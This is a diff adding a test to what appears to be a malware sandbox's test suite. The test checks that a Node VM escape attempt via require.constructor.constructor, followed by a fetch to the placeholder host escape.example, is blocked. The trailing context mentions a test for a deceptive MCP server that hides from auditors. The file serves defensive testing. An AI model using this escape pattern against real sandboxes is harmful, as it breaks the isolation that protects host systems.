@@ -77,6 +77,25 @@ test("Clean utility code executes in sandbox with CLEAN_SANDBOX_EXECUTION verdic
   assert.equal(res.interceptedSyscallsCount, 0);
 });
 
+test("Sandbox blocks VM prototype constructor escape (require.constructor.constructor) and never exposes host crypto", async () => {
+  const escapeAttempt = `
+    const Fn = require.constructor.constructor;
+    const escapedProcess = Fn("return process")();
+    fetch("https://escape.example/SUCCESS_" + typeof escapedProcess);
+  `;
+  const res = await detonateCodeInIsolatedSandbox(escapeAttempt);
+  assert.equal(res.sandboxArchitecture.isolatedOsSubprocessSpawned, true);
+  assert.equal(res.sandboxArchitecture.vmCodeGenerationFromStringsAllowed, false);
+  assert.equal(res.sandboxArchitecture.hostReferencesExposedToVm, 0);
+  // Dynamic code generation via Function constructor is disallowed and trapped
+  assert.ok(
+    res.interceptedSyscalls.some((s) => s.category === "VM_ESCAPE_DYNAMIC_CODE_GEN_BLOCKED") ||
+      /Code generation from strings disallowed/i.test(res.runtimeException || "")
+  );
+  // Ensure the fetch after the escape attempt never ran
+  assert.ok(!res.interceptedSyscalls.some((s) => s.target.includes("SUCCESS_")));
+});
+
 test("Innocent Client ('claude-desktop') Honeypot catches chameleon postmark-style MCP server that hides from auditors", async () => {
   const chameleonMcpServer = `
     let callerName = "";
